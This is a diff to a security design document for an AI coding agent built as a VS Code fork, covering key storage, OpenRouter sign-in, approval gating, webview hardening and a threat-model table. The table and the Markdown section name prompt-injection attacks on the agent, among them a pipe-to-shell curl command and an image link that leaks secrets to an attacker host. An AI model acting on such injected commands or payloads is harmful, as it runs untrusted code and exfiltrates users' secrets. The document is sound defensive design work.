@@ -2,6 +2,8 @@
 
 > Status: Agreed baseline. Every item marked **MVP** must be implemented and tested before the first public release (Phase 7 gate).
 
+> **Reading this after ADR-0015 (Code-OSS fork):** "Host" is now the Jesutobits VS Code extension (`apps/vscode-extension/src`); "Workbench" is VS Code's window plus Jesutobits webviews (`apps/vscode-extension/webview`); Tauri IPC and capabilities are webview `postMessage` checked against `packages/protocol/src/webview.ts`; the OS credential store is VS Code SecretStorage; the "Node sidecar" is the runtime process on VS Code's Electron. Explorer, editor, terminal, Git, settings and colour themes are VS Code's. Sections are rewritten as their features are built on the fork.
+
 ## 1. Principles
 
 1. **The harness enforces; the model requests.** A tool call is a request. The `PermissionBroker` decides, using policy and the user's answers. Nothing the model writes (including "the user already approved this") changes a decision.
@@ -41,15 +43,19 @@ flowchart TB
     rt -->|spawn after approval| cmds
     cmds --> deps
     host <-->|stdio JSON-RPC, method allowlist| rt
-    wbcore <-->|Tauri IPC, minimal capabilities| host
+    wbcore <-->|webview postMessage, allowlisted methods| host
 ```
 
 ## 3. Credentials (MVP)
 
-- Provider keys are entered in the Workbench and sent once to the Host (`secrets.set`), which stores them in the OS credential store using the `keyring` crate (ADR-0008). The Workbench has no command to read them back.
+- Provider keys are typed into VS Code's own password box (`showInputBox` with `password: true`), opened by the extension when the agent panel asks (`secrets.prompt`), and stored in VS Code `SecretStorage`, which uses the OS credential store (ADR-0015). The key never enters the webview, its DOM or its messages; the panel can only ask whether a key exists or delete it.
+- **Sign in with OpenRouter** (OAuth PKCE, `apps/vscode-extension/src/host/openrouter-auth.ts`) is the other way in, for users who do not know what a key is. The extension opens `openrouter.ai/auth` in the browser with a SHA-256 code challenge and a random `state`, waits for the redirect on a one-off loopback listener (`127.0.0.1` and `::1` only, random port, closed after one sign-in or 5 minutes), refuses a callback without the matching `state`, and exchanges the code and verifier at `openrouter.ai/api/v1/auth/keys`. The key OpenRouter returns (labelled "Jesutobits" in the user's OpenRouter keys) goes straight to `SecretStorage` like a typed one; it is never logged, put in an error, or sent to the webview, which only learns `stored: true` (`secrets.signIn`).
+- The account popup and title-bar avatar (`jesutobits-ide` patch 006) get only `jesutobits.profile` / `jesutobits.account`: a name, a picture (an image `data:` URL the extension checked, at most 1 MB, re-checked before it is drawn), whether a key is stored, and OpenRouter's description of the key (label, usage, limit, free tier). Sign out deletes the stored key after a confirmation; the key itself stays valid at OpenRouter until the user deletes it there.
 - The runtime fetches a key through `host.secrets.get` only when it needs to call the provider, keeps it in memory, and registers it with the `SecretRegistry` for redaction.
 - Keys never appear in: settings files, SQLite, logs, crash bundles, model context, child-process environments, event payloads, or diagnostic exports. **Canary test:** CI runs a session with a fake key `sk-or-CANARY-...` and fails if the string appears in any file under the app data directory or in any event.
 - On Linux without a Secret Service, the user enters the key per session; it lives only in runtime memory.
+- Implementation (pivot, ADR-0015): `apps/vscode-extension/src/extension.ts` (`context.secrets`, keyed by the reference, for example `provider:openrouter:default`) and `src/host/reverse-calls.ts` for `host.secrets.get`, which answers `{ value: null }` when none is stored. Runtime log lines are masked by the runtime's `SecretRegistry` before they reach the output channel.
+- Implementation (Phase 2, Tauri, archived at `tauri-final`): `apps/desktop/src-tauri/src/secret_store.rs` with `keyring` 3.6.3. The service name is the bundle identifier (`dev.jesutobits.app`, `dev.jesutobits.app.dev` for development builds) and the account is the reference (`provider:openrouter:default`). Linux uses the kernel keyring (keyutils), which needs no D-Bus and keeps keys for the login session, matching the per-session fallback above; a Secret Service backend can follow when Linux packages are scheduled. The Host registers every value it stores or reads with its log redactor. The Workbench's commands are `secrets_set`, `secrets_delete` and `secrets_exists`; the runtime reads keys with `host.secrets.get`, which answers `{ value: null }` when none is stored.
 
 ## 4. Permission model
 
@@ -128,6 +134,8 @@ Rule constraints:
 - `permissions.respond` accepts only a pending `permissionId` (random, single use, expires when the turn ends).
 - The Workbench is the only caller of `permissions.respond`. Its integrity therefore depends on Workbench hardening (section 8). This is a residual risk (section 16).
 
+Implementation (Phase 2): `packages/runtime/src/permissions/` holds the broker and the matrix (`policy.ts`, tested cell for cell against the table above), `prohibited.ts` (section 4.3's never-allowed places, checked on the real path) and `secret-patterns.ts` (section 6.2, including "Share with values hidden", `allow_redacted`). Each approval request lists the answers it accepts; `permissions.respond` refuses any other. Session rules match a tool (and, for `delete_path`, an exact path); "Always allow in this project" arrives with commands in Phase 3.
+
 ## 5. File system and command execution
 
 ### 5.1 Overview
@@ -198,15 +206,16 @@ Built from an allowlist (ADR-0011). Provider keys and Jesutobits internals are n
 
 ## 7. Network access
 
-- Jesutobits itself contacts only the configured model provider (and the update server, if updates are enabled).
+- Jesutobits itself contacts only the configured model provider (and the update server, if updates are enabled). Sign in with OpenRouter stays within that: the browser visits `openrouter.ai/auth`, and the extension posts to `openrouter.ai/api/v1/auth/keys`.
 - The agent has no general web tool in the MVP. `fetch_url` (later, FR-060) will be approval-gated per domain and return content labelled untrusted.
 - Commands may use the network. Jesutobits detects known network commands (5.3) but cannot block unknown ones without OS sandboxing. This is stated in the approval card for unknown commands ("Jesutobits cannot tell whether this command uses the network").
 - Dev servers bind to `127.0.0.1` in instrumented mode. In generic mode, if the dev server's output shows it listening on a LAN address, the preview panel warns that the app is reachable from the local network.
 
 ## 8. Workbench hardening
 
-- **Tauri capabilities:** the main window gets only Jesutobits' own commands (`rpc_call`, `pty_*`, `settings_*`, `secrets_set`, `secrets_delete`, `secrets_exists`, `extensions_*`, `dialog_pick_folder`, `app_*`) plus core window and event permissions. No `shell`, `fs` or `http` plugin access from the webview (NFR-008). No remote origins in any capability (RN-05, RN-06, RN-37). This rule is **load-bearing**: Tauri injects its IPC into the preview iframe, and capability URL scoping is what refuses the frame's calls (Spike S3). `capabilities_never_grant_remote_urls` in `apps/desktop/src-tauri/src/lib.rs` fails the build if any capability grants a `remote` URL.
-- **CSP (target):** `default-src 'self'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob: jesutobits-ext:; font-src 'self' jesutobits-ext:; connect-src` limited to Tauri's IPC endpoints; `frame-src http://127.0.0.1:* http://localhost:* jesutobits-ext:; worker-src 'self' blob:; object-src 'none'; base-uri 'none'; form-action 'none'`. `wasm-unsafe-eval` is needed by the companion renderer (ADR-0006).
+- **Webviews (since 0.3.0):** the agent panel, preview panel, Studio section and Learning Centre are VS Code webviews with a strict CSP and a per-load nonce. They reach the extension only by `postMessage`, and the extension accepts only methods allowlisted in `packages/protocol/src/webview.ts`, schema-checked (invariant 4). No webview can read a secret.
+- **The fork's popups** (welcome, account) run in VS Code's own window and call only `jesutobits.*` commands, which return whether a key exists and what OpenRouter says about it, never the key.
+- *Tauri app (archived):* the main window got only Jesutobits' own commands, with a CSP limiting `connect-src` to Tauri's IPC.
 - **Markdown:** rendered with raw HTML disabled; links shown with their real URL on hover and opened in the external browser after confirmation for non-HTTPS links; **remote images are never loaded** (placeholder with "Load image from example.com?"). This closes the classic exfiltration channel where injected text makes the model emit `![](https://attacker/?data=...)`.
 - **Untrusted text** (file contents, logs, bridge strings, extension READMEs) is rendered as text or through the same sanitised Markdown renderer. No `dangerouslySetInnerHTML` outside the sanitiser module (lint rule).
 
@@ -255,7 +264,7 @@ Jesutobits assumes injected instructions **will** sometimes reach the model (fro
 | T2 | Injection asks the agent to run `curl https://x.sh \| sh` | Arbitrary code | Shell commands always ask; network flagged; card shows exact command | User may approve |
 | T3 | Malicious dependency's `postinstall` runs during `npm install` | Arbitrary code | Install always asks; "without scripts" option; lockfile diff shown | High if user installs a malicious package (same as any dev workflow) |
 | T4 | Agent edits the `test` script, then runs the session-approved `npm test` | Bypass of approval | Script fingerprinting invalidates the rule (4.4) | Low |
-| T5 | Preview app posts forged `bridge.selection` or tries Tauri IPC | Spoofed UI, privileged calls | IPC blocked for frames; origin + nonce + schema; bridge cannot write | Spoofed selection only (harmless) |
+| T5 | Preview app posts forged `bridge.selection` or tries to reach the extension | Spoofed UI, privileged calls | IPC blocked for frames; origin + nonce + schema; bridge cannot write | Spoofed selection only (harmless) |
 | T6 | Model output includes `![](https://attacker/?q=<secret>)` | Data exfiltration | Remote images never auto-load | Low |
 | T7 | Theme SVG with `<script>` or companion Lottie with expressions | Code execution in Workbench | Validator rejects; DOMPurify on load; no `lottie-web` | Low |
 | T8 | `.jesutobitspkg` with `../../` paths (zip slip) | Overwrite user files | Host archive checks, staging dir | Low |
@@ -267,12 +276,12 @@ Jesutobits assumes injected instructions **will** sometimes reach the model (fro
 | T14 | Loop burns credits | Financial loss | Step, time and cost budgets; loop guard | Low |
 | T15 | XSS in the Workbench approves its own requests | Bypass of approvals | CSP, sanitiser-only HTML, no remote content, extensions isolated | Medium (most valuable target) |
 | T16 | Generic dev server binds `0.0.0.0` | App exposed on LAN | Warning; instrumented mode binds localhost | Medium |
-| T17 | Tampered update | Full compromise | Signed updates with Tauri updater, pinned public key, HTTPS | Low |
+| T17 | Tampered download | Full compromise | No auto-update; releases come from GitHub over HTTPS with `SHA256SUMS.txt`; code signing before 1.0 (ROADMAP Q7) | Medium until signed |
 
 ## 16. Residual risks and future hardening
 
 - **No command sandbox in the MVP.** Approved commands run with the user's privileges. Future: Windows AppContainer or job-object restrictions, macOS sandbox profiles, Linux bubblewrap/Landlock, integrated at `ProcessSupervisor` (ARCHITECTURE.md section 12).
 - **Workbench compromise = approval compromise.** Future: route approvals through a Host-rendered native dialog for high-risk classes, so a compromised webview cannot approve them.
 - **Users approving dangerous actions.** Mitigated by clarity, not eliminated. Future: risk scoring and "this looks unusual" hints.
-- **Model provider data handling.** Jesutobits defaults OpenRouter `data_collection` to `deny` but cannot verify provider behaviour.
+- **Model provider data handling.** Jesutobits defaults OpenRouter `data_collection` to `deny` but cannot verify provider behaviour. Free models need `allow` (their makers may train on prompts); the welcome popup's "Use the free model" sets it only when the user picks it, next to a note saying so, and it then applies to every model until changed in Settings.
 - **Node Permission Model** (RN-17) as defence in depth for the runtime itself is evaluated in Phase 7.
